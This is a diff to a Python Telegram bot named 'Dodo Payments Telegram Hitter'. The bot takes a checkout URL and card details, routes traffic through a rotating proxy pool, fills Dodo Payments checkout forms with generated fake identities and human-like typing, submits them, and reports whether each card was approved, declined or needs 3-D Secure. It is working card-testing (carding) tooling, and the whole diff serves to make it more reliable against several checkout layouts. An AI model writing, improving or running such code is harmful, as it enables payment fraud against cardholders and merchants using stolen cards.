@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """
 Dodo Payments Telegram Hitter
-SMART AUTO-FILL BUILD: Analyzes 2 checkout modes, auto-generates identity, handles iframes.
+ULTIMATE SMART BUILD: Handles all 3 Dodo UI states (Direct Card, Minimal Zip, Expandable Pay Button).
 """
 
 import asyncio
@@ -205,8 +205,8 @@ async def fill_any_frame(page: Page, selectors: list, value: str) -> bool:
         return True
     except Exception: return False
 
-async def fill_any_frame_human(page: Page, selectors: list, value: str, timeout: int = 8000) -> bool:
-    loc = await find_first_visible(page, selectors, 3000)
+async def fill_any_frame_human(page: Page, selectors: list, value: str, timeout: int = 6000) -> bool:
+    loc = await find_first_visible(page, selectors, 2000)
     if loc:
         try: await human_type(loc, value); return True
         except Exception: pass
@@ -310,28 +310,51 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
             page = await context.new_page()
             
             log.info(f"Hitting {url} via proxy: {proxy_url if proxy_url else 'Direct'}")
-            
-            # Wait longer for iframes to render
             await page.goto(url, wait_until="domcontentloaded", timeout=45000); await asyncio.sleep(4.0)
 
-            # 1. Fill Email first (usually present on the form)
-            email_sels = ['input[type="email"]','input[autocomplete="email"]','input[name*="email" i]']
-            email_ok = await fill_any_frame_human(page, email_sels, forced_email if forced_email else generate_identity()["email"], timeout=3000)
-            if email_ok: log.info("Email filled")
+            # ── STATE ANALYZER ──
+            # Check what type of checkout this is before doing anything
+            log.info("Analyzing checkout page layout...")
+            
+            # Generate identity early
+            identity = generate_identity("US")
+            if forced_email: identity["email"] = forced_email
+            result["identity"] = identity
 
-            # 2. Fill Card Details (iframe retry logic)
+            # State 1: Expandable Pay Button (Screenshot logic)
+            # Agar bada black "Pay" button hai, toh pehle usko click karo
+            pay_btn_sels = ['button:has-text("Pay"):visible', 'button[type="submit"]:visible']
+            pay_btn = await find_first_visible(page, pay_btn_sels, 1500)
+            if not pay_btn:
+                _, pay_btn = await find_first_visible_any_frame(page, pay_btn_sels, 1500)
+            
+            if pay_btn:
+                log.info("Detected 'Pay' button state. Clicking it to reveal form...")
+                try:
+                    await pay_btn.click()
+                    await asyncio.sleep(3.0) # Wait for Email and Card fields to slide down
+                except Exception: pass
+
+            # Fill Email (Usually required in all states)
+            email_sels = ['input[type="email"]','input[autocomplete="email"]','input[name*="email" i]']
+            email_ok = await fill_any_frame_human(page, email_sels, identity["email"], timeout=4000)
+            if email_ok: 
+                log.info("Email filled")
+                await asyncio.sleep(1.0) # Email dalne ke baad card field aata hai
+
+            # Fill Card Details with robust retry
             card_sels = ['input[autocomplete="cc-number"]','input[data-elements-stable-field-name="cardNumber"]','input[name*="cardnumber" i]','input[name*="card" i][name*="number" i]','input[placeholder*="card number" i]','input[inputmode="numeric"][maxlength="19"]','input[name="number"]']
             
             card_ok = False
-            for attempt in range(3):
+            for attempt in range(5):
                 log.info(f"Looking for card field... Attempt {attempt+1}")
-                card_ok = await fill_any_frame_human(page, card_sels, card, timeout=6000)
+                card_ok = await fill_any_frame_human(page, card_sels, card, timeout=5000)
                 if card_ok: break
-                await asyncio.sleep(3)
+                await asyncio.sleep(2.5)
                 
             if not card_ok:
-                result["error"] = "checkout form did not load (Iframe Timeout)"; result["screenshot_b64"] = base64.b64encode(await page.screenshot(full_page=True)).decode(); return result
-            log.info("Card filled")
+                result["error"] = "checkout form did not load (Card field never appeared)"; result["screenshot_b64"] = base64.b64encode(await page.screenshot(full_page=True)).decode(); return result
+            log.info("Card filled successfully")
 
             exp_combined = ['input[autocomplete="cc-exp"]','input[data-elements-stable-field-name="cardExpiry"]','input[placeholder*="mm" i][placeholder*="yy" i]','input[name*="exp" i]','input[placeholder*="expiry" i]']
             exp_ok = await fill_any_frame_human(page, exp_combined, f"{month}/{year[-2:]}", timeout=3000)
@@ -342,7 +365,7 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
             cvv_sels = ['input[autocomplete="cc-csc"]','input[data-elements-stable-field-name="cardCvc"]','input[name*="cvv" i]','input[name*="cvc" i]','input[placeholder*="cvv" i]','input[placeholder*="cvc" i]','input[placeholder*="security" i]']
             await fill_any_frame_human(page, cvv_sels, cvv, timeout=3000)
 
-            # 3. Detect checkout mode & fill address
+            # ── ADDRESS & AUTO-FILL ──
             country_code = "US"
             try:
                 cs = await find_first_visible(page, ['select[autocomplete="country"]','select[name*="country" i]','select[id*="country" i]'], 1000)
@@ -357,6 +380,7 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
             if forced_email: identity["email"] = forced_email
             result["identity"] = identity; result["country"] = country_code
 
+            # Scroll down to reveal billing fields
             try:
                 for fr in page.frames:
                     try: await fr.evaluate("window.scrollBy(0, 400)")
@@ -367,7 +391,6 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
             mode = await detect_mode(page); result["mode"] = mode
             log.info(f"Detected Mode: {mode}")
 
-            # Auto-fill details based on mode
             postal_sels = ['input[autocomplete="postal-code"]','input[name*="zip" i]','input[name*="postal" i]','input[name*="postcode" i]','input[id*="zip" i]','input[placeholder*="zip" i]','input[placeholder*="postal" i]']
             street_sels = ['input[autocomplete="address-line1"]','input[name*="street" i]','input[name*="address" i]:not([name*="email"])','input[id*="street" i]']
             city_sels = ['input[autocomplete="address-level2"]','input[name*="city" i]','input[id*="city" i]']
@@ -388,7 +411,7 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
             else:
                 await set_country(page, identity["country"]); await asyncio.sleep(0.8); await fill_any_frame(page, postal_sels, identity["postal"])
 
-            # 4. Phone if required
+            # Phone
             await asyncio.sleep(0.4)
             phone_frame, phone_loc = await find_first_visible_any_frame(page, ['input[type="tel"]','input[name*="phone" i]','input[autocomplete="tel"]'], 1000)
             if phone_loc:
@@ -399,7 +422,8 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
                         for ch in str(phone): await phone_loc.type(ch, delay=random.randint(30, 55))
                 except Exception: pass
 
-            # 5. Submit
+            # ── SUBMIT ──
+            # Refresh the submit button locator (DOM may have changed)
             submit_sels = ['button[type="submit"]:visible','button:has-text("Pay"):visible','button:has-text("Complete"):visible','button:has-text("Place order"):visible','button:has-text("Subscribe"):visible','button:has-text("Buy"):visible','button[id*="pay" i]:visible','button[class*="submit" i]:visible','button[class*="pay" i]:visible']
             original_url = page.url
             submit_loc = await find_first_visible(page, submit_sels, 2000)
@@ -411,7 +435,7 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
                     except Exception: await page.keyboard.press("Enter")
                 else: await page.keyboard.press("Enter")
 
-            # 6. Check status
+            # ── CLASSIFICATION ──
             status = "UNKNOWN"; snippet = ""
             for i in range(16):
                 await asyncio.sleep(0.4 if i == 0 else 1.0)
@@ -459,96 +483,66 @@ bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML")
 
 @bot.message_handler(commands=["start", "help"])
 def cmd_start(message: Message):
-    bot.reply_to(message,
-        "<b>Dodo Hitter (Smart Auto-Fill)</b>\n\n"
-        "Send:\n"
-        "<code>checkout_url card|mm|yyyy|cvv</code>\n\n"
-        "Proxy commands:\n"
-        "• <code>/setproxy</code> - Add a working proxy\n"
-        "• <code>/showproxies</code> - View active proxies"
-    )
+    bot.reply_to(message, "<b>Dodo Hitter (Smart 3-State)</b>\n\nSend:\n<code>url card|mm|yyyy|cvv</code>")
 
 @bot.message_handler(commands=["setproxy"])
 def cmd_setproxy(message: Message):
-    msg = bot.reply_to(message, "⚙️ Send the proxy in format: <code>http://user:pass@ip:port</code>\n\nSend /cancel to abort.")
+    msg = bot.reply_to(message, "⚙️ Send proxy: <code>http://user:pass@ip:port</code>\n\nSend /cancel to abort.")
     bot.register_next_step_handler(msg, process_proxy_input)
 
 def process_proxy_input(message: Message):
-    if message.text == "/cancel":
-        bot.reply_to(message, "❌ Proxy addition cancelled.")
-        return
+    if message.text == "/cancel": return bot.reply_to(message, "❌ Cancelled.")
     proxy_url = message.text.strip()
-    if not proxy_url.startswith("http") and not proxy_url.startswith("socks"):
-        bot.reply_to(message, "❌ Invalid format. Must start with http:// or socks5://")
-        return
-    status_msg = bot.reply_to(message, f"⏳ Testing proxy... Please wait.")
+    if not proxy_url.startswith("http") and not proxy_url.startswith("socks"): return bot.reply_to(message, "❌ Invalid format.")
+    status_msg = bot.reply_to(message, f"⏳ Testing proxy...")
     fut = executor.submit(lambda: asyncio.run(test_proxy(proxy_url)))
-
     def _callback(fut):
         try: is_working, reason = fut.result()
         except Exception as e: is_working, reason = False, str(e)
         if is_working:
             proxies = load_proxies()
-            if proxy_url not in proxies:
-                proxies.append(proxy_url); save_proxies(proxies)
-                bot.edit_message_text(f"✅ Proxy working! Added.\nTotal proxies: {len(proxies)}", message.chat.id, status_msg.message_id)
-            else: bot.edit_message_text(f"⚠️ Proxy already exists.", message.chat.id, status_msg.message_id)
-        else: bot.edit_message_text(f"❌ Proxy failed test: {reason}", message.chat.id, status_msg.message_id)
+            if proxy_url not in proxies: proxies.append(proxy_url); save_proxies(proxies)
+            bot.edit_message_text(f"✅ Working! Total: {len(proxies)}", message.chat.id, status_msg.message_id)
+        else: bot.edit_message_text(f"❌ Failed: {reason}", message.chat.id, status_msg.message_id)
     fut.add_done_callback(_callback)
 
 @bot.message_handler(commands=["showproxies"])
 def cmd_showproxies(message: Message):
     proxies = load_proxies()
-    if not proxies: return bot.reply_to(message, "No proxies in pool yet. Add one with /setproxy.")
-    text = f"🌐 <b>Global Proxy Pool ({len(proxies)} active)</b>\n\n"
-    for p in proxies: text += f"<code>{p}</code>\n"
-    if len(text) > 4000: text = text[:3900] + "\n... and more"
-    bot.reply_to(message, text)
+    if not proxies: return bot.reply_to(message, "No proxies yet.")
+    text = f"🌐 <b>Proxies ({len(proxies)})</b>\n\n" + "\n".join([f"<code>{p}</code>" for p in proxies])
+    bot.reply_to(message, text[:4000])
 
 def _run_hit(parsed: dict) -> dict: return asyncio.run(hit_checkout(parsed))
 
 @bot.message_handler(func=lambda m: True)
 def handle_message(message: Message):
-    text = message.text or ""
-    parsed, err = parse_message(text)
+    parsed, err = parse_message(message.text or "")
     if err: return bot.reply_to(message, f"❌ {err}")
 
-    masked = parsed["card"][-4:]
-    status_msg = bot.reply_to(message, f"⏳ Hitting … <code>•••• {masked}</code>")
+    status_msg = bot.reply_to(message, f"⏳ Hitting … <code>•••• {parsed['card'][-4:]}</code>")
 
     def _callback(fut):
         try: result = fut.result()
-        except Exception as e: return bot.edit_message_text(f"❌ Runner error: {e}", message.chat.id, status_msg.message_id)
+        except Exception as e: return bot.edit_message_text(f"❌ Error: {e}", message.chat.id, status_msg.message_id)
 
-        status = result["status"]; mode = result.get("mode", "?")
-        snippet = (result.get("snippet") or "")[:300].replace("<", "&lt;").replace(">", "&gt;")
-        ident = result.get("identity", {}); email = ident.get("email", ""); country = result.get("country", "?"); proxy_used = result.get("proxy", "None")
+        status = result["status"]; mode = result.get("mode", "?"); snippet = (result.get("snippet") or "")[:300]
+        ident = result.get("identity", {})
         emoji = {"APPROVED":"✅","DECLINED":"❌","3DS_REQUIRED":"🔐","UNKNOWN":"❓","ERROR":"💥"}.get(status, "•")
 
-        text_out = (
-            f"{emoji} <b>{status}</b>\n"
-            f"Mode: <code>{mode}</code>\nCountry: <code>{country}</code>\n"
-            f"Card: <code>•••• {masked}</code>\nEmail: <code>{email}</code>\n"
-            f"Proxy: <code>{proxy_used}</code>\n"
-        )
-        if result.get("error"): text_out += f"Error: <code>{result['error']}</code>\n"
-        if snippet: text_out += f"\n<pre>{snippet}</pre>"
-
-        try: bot.edit_message_text(text_out, message.chat.id, status_msg.message_id)
-        except Exception: pass
+        text_out = f"{emoji} <b>{status}</b>\nMode: {mode}\nCard: •••• {parsed['card'][-4:]}\nEmail: {ident.get('email','')}\n"
+        if result.get("error"): text_out += f"Error: {result['error']}\n"
+        bot.edit_message_text(text_out, message.chat.id, status_msg.message_id)
 
         if result.get("screenshot_b64"):
-            try:
-                import io; photo = io.BytesIO(base64.b64decode(result["screenshot_b64"])); photo.name = "result.png"
-                bot.send_photo(message.chat.id, photo, caption=f"{status} | {mode} | {country}")
-            except Exception: pass
+            import io; photo = io.BytesIO(base64.b64decode(result["screenshot_b64"])); photo.name = "result.png"
+            bot.send_photo(message.chat.id, photo, caption=f"{status}")
 
     fut = executor.submit(_run_hit, parsed)
     fut.add_done_callback(_callback)
 
 if __name__ == "__main__":
-    log.info("Dodo Hitter bot starting (Smart Auto-Fill)...")
+    log.info("Dodo Hitter bot starting...")
     while True:
         try: bot.infinity_polling(timeout=60, long_polling_timeout=60, none_stop=True)
-        except Exception as e:
-            log.error(f"Polling crashed: {e}. Restarting in 5s…"); time.sleep(5)
+        except Exception as e: time.sleep(5)
